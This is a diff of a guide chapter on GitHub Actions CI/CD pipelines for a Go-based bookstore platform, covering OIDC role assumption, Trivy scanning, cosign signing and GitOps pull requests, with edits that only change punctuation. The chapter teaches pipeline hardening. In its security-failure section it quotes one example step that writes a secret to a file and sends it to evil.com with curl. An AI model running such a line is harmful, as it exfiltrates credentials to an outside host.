@@ -1,6 +1,6 @@
-# 15.02 — Application CI/CD pipelines
+# 15.02: Application CI/CD pipelines
 
-> The application-side CI/CD pipeline for the Bookstore Platform — GitHub
+> The application-side CI/CD pipeline for the Bookstore Platform: GitHub
 > Actions for the Go services (catalog, orders, payments-worker). Stages
 > in real order with real action names; build caching strategy (Go
 > modules + Docker buildx GHA cache); fail-fast; branch protection rules
@@ -31,26 +31,26 @@ sibling infra CI/CD via OIDC
 [ch.15.01](01-pr-to-production-lifecycle.md) drew the eight-stage loop;
 stages 1–4 (commit, PR, CI, review/merge) and the front half of stage 5
 (GitOps PR opened) are the **application CI pipeline**. Part 07 ch.03
-already shipped a generic GitHub Actions workflow for the v1 Bookstore —
+already shipped a generic GitHub Actions workflow for the v1 Bookstore:
 GHCR push, matrix over four services, the cosign keyless flow. That
 chapter's job was teaching the *shape* of the pipeline.
 
 This chapter's job is the production deepening. Three concrete gaps
 between the v1 workflow and a real platform CI:
 
-1. **Cloud-specific push paths** — the platform pushes to **ECR**, not
+1. **Cloud-specific push paths**: the platform pushes to **ECR**, not
    GHCR, via short-lived OIDC role assumption (no static `AWS_ACCESS_KEY`
    in repository secrets). Part 14 ch.07 set up the same OIDC trust for
    Terraform's `apply`; application CI now consumes it.
 
-2. **Per-service integration test suites** — the v1 services ship no
+2. **Per-service integration test suites**: the v1 services ship no
    tests; the v2 services have real test profiles (catalog reads a DB,
    orders writes a DB and publishes events, payments-worker consumes
    events and calls a payment-provider stub). Each workflow brings up
    the dependencies as GitHub Actions service containers and enforces a
    coverage gate calibrated to the service's risk profile.
 
-3. **The GitOps-PR seam, in detail** — Part 07 ch.03 ended with `kustomize
+3. **The GitOps-PR seam, in detail**: Part 07 ch.03 ended with `kustomize
    edit set image` + `git commit` on the same repo. The platform CI/CD
    pipeline opens a **PR against a separate GitOps repo** (the trust
    direction from ch.15.01); that PR's `body:` carries the cosign
@@ -60,7 +60,7 @@ between the v1 workflow and a real platform CI:
 The chapter also names the **two pipeline-shaped security failures** Part
 15 cares about most:
 
-- **The "CI ate my repo" footgun** — an untrusted PR (from a fork or an
+- **The "CI ate my repo" footgun**: an untrusted PR (from a fork or an
   external contributor) running a workflow that has access to secrets. A
   single `echo "$AWS_SECRET" > /tmp/x; curl evil.com -d @/tmp/x` step
   exfiltrates every secret the workflow can see. The workflows in
@@ -88,14 +88,14 @@ scope, branch-environment mapping, and fail-fast.**
 
 - **Trust direction (the one rule from ch.15.01).** CI **never** holds a
   cluster credential. CI gets:
-  - ECR push permissions (via OIDC role assumption — short-lived; no
+  - ECR push permissions (via OIDC role assumption, short-lived; no
     static keys)
   - GitOps repo PR-write permissions (via a fine-grained PAT or GitHub
     App token, scoped to `contents: write` + `pull-requests: write` on
     *only* that repo)
   CI does **not** get: a `kubeconfig`, Argo CD admin tokens, Vault
   tokens, cluster service-account JWTs. Compromising CI compromises the
-  registry + the GitOps repo's PR queue (bad enough — see "CI ate my
+  registry + the GitOps repo's PR queue (bad enough, see "CI ate my
   repo" below), but **does not** give an attacker arbitrary cluster
   control. The cluster's apply rights belong to Argo CD's controller
   alone.
@@ -130,7 +130,7 @@ scope, branch-environment mapping, and fail-fast.**
 
 - **Coverage gates are calibrated to *risk*, not vibe.** catalog (read-
   only): no coverage gate, race detector on. orders (writes orders): 70%
-  on `main` only — PRs are informational. payments-worker (money): 80%
+  on `main` only: PRs are informational. payments-worker (money): 80%
   on every event, including PRs. The asymmetry encodes a real product
   decision: a money-handler bug is unrecoverable; a catalog read bug is
   a refresh. Cargo-culting one threshold across services trains
@@ -186,13 +186,13 @@ operations around them.
 
 ## Diagrams
 
-### The Bookstore catalog workflow — five jobs, real action names (Mermaid)
+### The Bookstore catalog workflow: five jobs, real action names (Mermaid)
 
 The
 [`examples/bookstore-platform/ci/.github-workflows-catalog.yml`](../examples/bookstore-platform/ci/.github-workflows-catalog.yml)
 DAG. Solid arrows are `needs:`; dashed arrows are the *outputs* each job
 produces and the next consumes. The dotted boundary is the **CI/CD seam**
-(ch.15.01) — the last node is a PR, not a deploy.
+(ch.15.01): the last node is a PR, not a deploy.
 
 ```mermaid
 flowchart TD
@@ -243,7 +243,7 @@ flowchart TD
 chapter's hands-on is reading
 [`examples/bookstore-platform/ci/.github-workflows-catalog.yml`](../examples/bookstore-platform/ci/.github-workflows-catalog.yml)
 job-by-job, then running the *locally-reproducible* pieces of the
-pipeline (the same idea as Part 07 ch.03 — what doesn't need OIDC or ECR
+pipeline (the same idea as Part 07 ch.03: what doesn't need OIDC or ECR
 is shown runnable). The chapter is deliberately one workflow walk-through;
 the orders and payments-worker workflows differ only in the test
 profile, and their differences are summarised at the end.
@@ -287,7 +287,7 @@ Open
 [`examples/bookstore-platform/ci/.github-workflows-catalog.yml`](../examples/bookstore-platform/ci/.github-workflows-catalog.yml).
 Five jobs, wired by `needs:`. Each is a "stage" from ch.15.01.
 
-**Job 1 — `lint-test`** (`runs-on: ubuntu-latest`). Path-filtered to
+**Job 1: `lint-test`** (`runs-on: ubuntu-latest`). Path-filtered to
 `app/catalog/**`. Sets up Go from the module's own `go` line
 (`go-version-file`), so the toolchain cannot drift from `go.mod`, with the
 module cache keyed by `go.sum`. Runs `go vet`, `golangci-lint` v2.15.0 (via
@@ -313,7 +313,7 @@ first step. Both images are pinned by digest. Those two services have no
 integration tests in this guide yet, so their job passes with nothing to run
 until one exists. **No cloud credentials.**
 
-**Job 3 — `scan`** (`runs-on: ubuntu-latest`, `needs: integration-test`).
+**Job 3: `scan`** (`runs-on: ubuntu-latest`, `needs: integration-test`).
 Trivy filesystem scan over the service's directory, with Trivy pinned to
 v0.76.1 (`version`, the pin the guide's own scan workflow uses), `severity:
 HIGH,CRITICAL`, `exit-code: '1'`, and `ignore-unfixed: true`.
@@ -324,7 +324,7 @@ re-scanning* of published images (Part 05 ch.03). The job uploads the
 report as an artifact for human inspection on failures. **No cloud
 credentials yet.**
 
-**Job 4 — `build-sign-push`** (`runs-on: ubuntu-latest`, `needs: scan`,
+**Job 4: `build-sign-push`** (`runs-on: ubuntu-latest`, `needs: scan`,
 `if: github.event_name == 'push' && github.ref == 'refs/heads/main'`).
 **This is the first job that needs cloud credentials. It runs in the
 `bookstore-publish` environment, which is the boundary; the `if:` is a
@@ -332,7 +332,7 @@ convenience** (the footgun section below explains why). A fork PR never
 reaches this job. On a merged-to-`main` push:
 
 1. `aws-actions/configure-aws-credentials` with `role-to-assume:
-   ${{ secrets.AWS_ROLE_ARN_ECR }}` and `audience: sts.amazonaws.com` —
+   ${{ secrets.AWS_ROLE_ARN_ECR }}` and `audience: sts.amazonaws.com`: 
    GitHub mints a short-lived JWT (the `id-token: write` permission
    on this job), STS exchanges it for role credentials that expire with the
    role session (one hour by default, see How it works). **No long-lived AWS
@@ -340,7 +340,7 @@ reaches this job. On a merged-to-`main` push:
 2. `aws-actions/amazon-ecr-login`, pinned by SHA (v2.1.7), logs Docker into
    ECR with those credentials.
 3. `docker/setup-qemu-action` + `docker/setup-buildx-action` set
-   up multi-arch builds. QEMU emulates arm64 on the amd64 runner — slow
+   up multi-arch builds. QEMU emulates arm64 on the amd64 runner: slow
    but reliable; for high-throughput builds, use a self-hosted arm64
    runner (Graviton) and skip QEMU. Part 14 ch.09 covers the Graviton
    migration; the workflow is **already Graviton-
@@ -357,10 +357,10 @@ reaches this job. On a merged-to-`main` push:
    `sbom: false` turn off BuildKit's own attestations. They are unsigned, so
    the chapter keeps one signed form for each: the CycloneDX SBOM in steps 7
    and 9, and the SLSA provenance in step 10.
-6. **Trivy again** — this time against the *pushed digest*
+6. **Trivy again**: this time against the *pushed digest*
    (`image-ref: ...@${{ steps.build.outputs.digest }}`). This catches
-   CVEs in the base image (distroless still has packages — `glibc`,
-   `tzdata` — that may have published CVEs after the image was last
+   CVEs in the base image (distroless still has packages: `glibc`,
+   `tzdata`, that may have published CVEs after the image was last
    refreshed). Same `--exit-code 1` gate. The two scans complement: the
    filesystem scan catches Go-module CVEs, the image scan catches
    base-layer CVEs.
@@ -372,8 +372,8 @@ reaches this job. On a merged-to-`main` push:
    unpacks this. In short: the runner uses its `id-token` JWT to authenticate
    to Sigstore Fulcio, which issues a ~10-minute X.509 cert
    bound to *this workflow's identity* (the cert's SAN is
-   `https://github.com/GITHUB_ORG/REPO/.github/workflows/catalog.yml@refs/heads/main`
-   — a Kyverno `verifyImages` rule can match exactly that). The cert +
+   `https://github.com/GITHUB_ORG/REPO/.github/workflows/catalog.yml@refs/heads/main`:
+   a Kyverno `verifyImages` rule can match exactly that). The cert +
    signature + a Rekor entry are stored; **no long-lived signing key is
    stored**.
 9. `cosign attest --type cyclonedx --predicate <SBOM> <IMAGE>@<DIGEST>`:
@@ -390,7 +390,7 @@ reaches this job. On a merged-to-`main` push:
     note): a matrix-job's `outputs:` collapses to the last-finishing
     leg, so artifact-per-leg is the correct pattern.
 
-**Job 5 — `update-gitops-pr`** (`runs-on: ubuntu-latest`,
+**Job 5: `update-gitops-pr`** (`runs-on: ubuntu-latest`,
 `needs: build-sign-push`, the same `if:` and the same `bookstore-publish`
 environment, because the GitOps token lives there). The CI/CD seam.
 
@@ -406,7 +406,7 @@ environment, because the GitOps token lives there). The CI/CD seam.
    release's `checksums.txt` before extracting. Never the
    `install_kustomize.sh` master script (Part 07 ch.03's anti-pattern
    warning).
-4. Validate the digest format (`grep '^sha256:'`) — refuse to write an
+4. Validate the digest format (`grep '^sha256:'`): refuse to write an
    empty or malformed digest. The shell guard catches the failure mode
    where a previous job silently produced an empty artifact, which would
    otherwise commit a broken image ref into the GitOps repo (a
@@ -436,7 +436,7 @@ environment, because the GitOps token lives there). The CI/CD seam.
 The five jobs are the eight stages from ch.15.01's loop, stages 3–5,
 mapped 1:1 onto a runnable workflow file.
 
-### 2. The orders and payments-worker workflows — what differs
+### 2. The orders and payments-worker workflows: what differs
 
 The
 [`.github-workflows-orders.yml`](../examples/bookstore-platform/ci/.github-workflows-orders.yml)
@@ -541,7 +541,7 @@ makes the safe pattern *enforceable at admission* via Kyverno
   `actions/setup-go`'s `cache: true`. A cache *hit* skips
   `go mod download` and reuses compiled packages (saves 30s+ per run).
   The Buildx cache (`cache-from: type=gha`) is keyed by job-scope
-  (`scope: catalog`) and reuses Docker *layers* across runs — a cache
+  (`scope: catalog`) and reuses Docker *layers* across runs: a cache
   hit means the multi-stage build's `go build` step doesn't re-run, and
   the `COPY --from=builder` only re-emits changed layers. Both caches
   are capped at GitHub's default of 10 GB per repository, and an entry not
@@ -567,7 +567,7 @@ makes the safe pattern *enforceable at admission* via Kyverno
   bytes are stable. cosign signs *the string* `sha256:HASH`; kubelet
   pulling `<IMAGE>@sha256:HASH` re-hashes the pulled bytes and refuses
   to start the container if they don't match. This is the property that
-  makes pinning by digest *mean* something — a tag is just a pointer
+  makes pinning by digest *mean* something. A tag is just a pointer
   that anyone with push access can move.
 
 - **`peter-evans/create-pull-request` reuses an existing PR if the
@@ -595,8 +595,8 @@ makes the safe pattern *enforceable at admission* via Kyverno
 
 - **The path filter is a runner-minutes optimisation, not a security
   boundary.** `paths: ['app/catalog/**']` makes the catalog workflow
-  *skip* when only `app/orders/` changes. It is a cost optimisation —
-  GitHub-hosted runner minutes are not free — and a focus optimisation
+  *skip* when only `app/orders/` changes. It is a cost optimisation. 
+  GitHub-hosted runner minutes are not free, and a focus optimisation
   (PR reviewers only see relevant CI noise). It is **not** a security
   boundary: a malicious PR can be crafted to match any path filter,
   and changes to the workflow file itself bypass it. The security
@@ -824,19 +824,19 @@ Checklist:
 
 ## Further reading
 
-- **Rosso et al., _Production Kubernetes_, ch.11 — Building Platform
+- **Rosso et al., _Production Kubernetes_, ch.11: Building Platform
   Services** (CI/CD as the delivery interface of an internal developer
   platform; the framing this chapter operationalises in GitHub Actions).
 - **Humble & Farley, _Continuous Delivery_, ch.5–6** (the deployment-
   pipeline-as-code discipline this chapter implements; the gate-DAG
   here is a 2026 specialisation of Humble & Farley's 2010 architecture).
-- **GitHub Actions docs — Security hardening for GitHub Actions**:
+- **GitHub Actions docs: Security hardening for GitHub Actions**:
   <https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions>
   (the authoritative reference for `pull_request_target`, OIDC, and
   fork-PR isolation).
-- Official / project docs: GitHub Actions —
-  <https://docs.github.com/en/actions>; AWS OIDC for GitHub Actions —
+- Official / project docs: GitHub Actions:
+  <https://docs.github.com/en/actions>; AWS OIDC for GitHub Actions:
   <https://docs.aws.amazon.com/IAM/latest/UserGuide/id_roles_providers_create_oidc.html>;
-  cosign keyless — <https://docs.sigstore.dev/cosign/openid_connect/>;
-  Trivy — <https://aquasecurity.github.io/trivy/>; syft —
+  cosign keyless: <https://docs.sigstore.dev/cosign/openid_connect/>;
+  Trivy: <https://aquasecurity.github.io/trivy/>; syft:
   <https://github.com/anchore/syft>.
